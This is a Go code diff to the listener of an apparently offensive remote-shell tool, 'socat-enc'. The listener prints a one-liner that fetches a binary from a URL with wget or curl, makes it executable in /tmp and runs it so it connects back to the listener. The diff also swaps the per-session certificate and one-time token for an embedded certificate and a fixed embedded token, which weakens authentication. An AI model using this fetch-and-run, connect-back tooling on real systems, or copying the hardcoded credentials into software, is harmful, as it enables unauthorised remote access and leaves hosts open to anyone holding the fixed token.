@@ -41,11 +41,6 @@ func runListen(args []string) (int, error) {
 		return 2, errors.New("listen: stdin must be an interactive terminal")
 	}
 
-	token, err := newToken()
-	if err != nil {
-		return 1, err
-	}
-
 	listenAddr := net.JoinHostPort(*bind, strconv.Itoa(*port))
 	ln, err := net.Listen("tcp", listenAddr)
 	if err != nil {
@@ -54,16 +49,15 @@ func runListen(args []string) (int, error) {
 	defer ln.Close()
 
 	advert := chooseAdvertise(*advertise, *bind, ln.Addr())
-	cert, fingerprint, err := generateServerCertificate(advert)
+	cert, fingerprint, err := loadEmbeddedListenerConfig()
 	if err != nil {
 		return 1, err
 	}
-	hostPort := net.JoinHostPort(advert, strconv.Itoa(*port))
 
 	fmt.Printf("[*] socat-enc %s listening on %s\n", version, ln.Addr())
-	fmt.Printf("[*] TLS 1.2+ with exact certificate pinning and one-time token authentication\n")
-	fmt.Printf("[*] Server certificate SHA-256: %s\n", fingerprint)
-	fmt.Printf("[*] Remote one-liner (advertising %s):\n%s\n", advert, buildOneLiner(*binaryURL, hostPort, fingerprint, token))
+	fmt.Printf("[*] TLS 1.2+ with embedded certificate pin and token authentication\n")
+	fmt.Printf("[*] Embedded certificate SHA-256: %s\n", fingerprint)
+	fmt.Printf("[*] Remote one-liner:\n%s\n", buildOneLiner(*binaryURL, formatRemoteTarget(advert, *port)))
 	fmt.Printf("[*] Waiting for an authenticated connection...\n")
 
 	tlsCfg := &tls.Config{
@@ -84,7 +78,7 @@ func runListen(args []string) (int, error) {
 			_ = tlsConn.Close()
 			continue
 		}
-		if err := authenticateClient(tlsConn, token); err != nil {
+		if err := authenticateClient(tlsConn, embeddedToken); err != nil {
 			fmt.Fprintf(os.Stderr, "[!] rejected %s: %v\n", remote, err)
 			_ = tlsConn.SetWriteDeadline(time.Now().Add(2 * time.Second))
 			_, _ = io.WriteString(tlsConn, "ERR authentication failed\n")
@@ -191,8 +185,29 @@ func shellQuote(s string) string {
 	return "'" + strings.ReplaceAll(s, "'", "'\\''") + "'"
 }
 
-func buildOneLiner(binaryURL, hostPort, fingerprint, token string) string {
-	quotedURL := shellQuote(binaryURL)
-	return fmt.Sprintf("(wget -qO /tmp/socat-enc %s || curl -fsSL %s -o /tmp/socat-enc) && chmod +x /tmp/socat-enc && /tmp/socat-enc connect %s --fingerprint %s --token %s",
-		quotedURL, quotedURL, shellQuote(hostPort), fingerprint, token)
+func shellQuoteIfNeeded(s string) string {
+	if s == "" {
+		return "''"
+	}
+	for _, r := range s {
+		if (r >= 'a' && r <= 'z') || (r >= 'A' && r <= 'Z') || (r >= '0' && r <= '9') || strings.ContainsRune("._-:/", r) {
+			continue
+		}
+		return shellQuote(s)
+	}
+	return s
+}
+
+func formatRemoteTarget(advertise string, port int) string {
+	if port == 4444 && !strings.Contains(advertise, ":") {
+		return advertise
+	}
+	return net.JoinHostPort(advertise, strconv.Itoa(port))
+}
+
+func buildOneLiner(binaryURL, target string) string {
+	u := shellQuoteIfNeeded(binaryURL)
+	t := shellQuoteIfNeeded(target)
+	return fmt.Sprintf("(wget -qO /tmp/socat-enc %s || curl -fsSL %s -o /tmp/socat-enc) && chmod +x /tmp/socat-enc && /tmp/socat-enc %s",
+		u, u, t)
 }
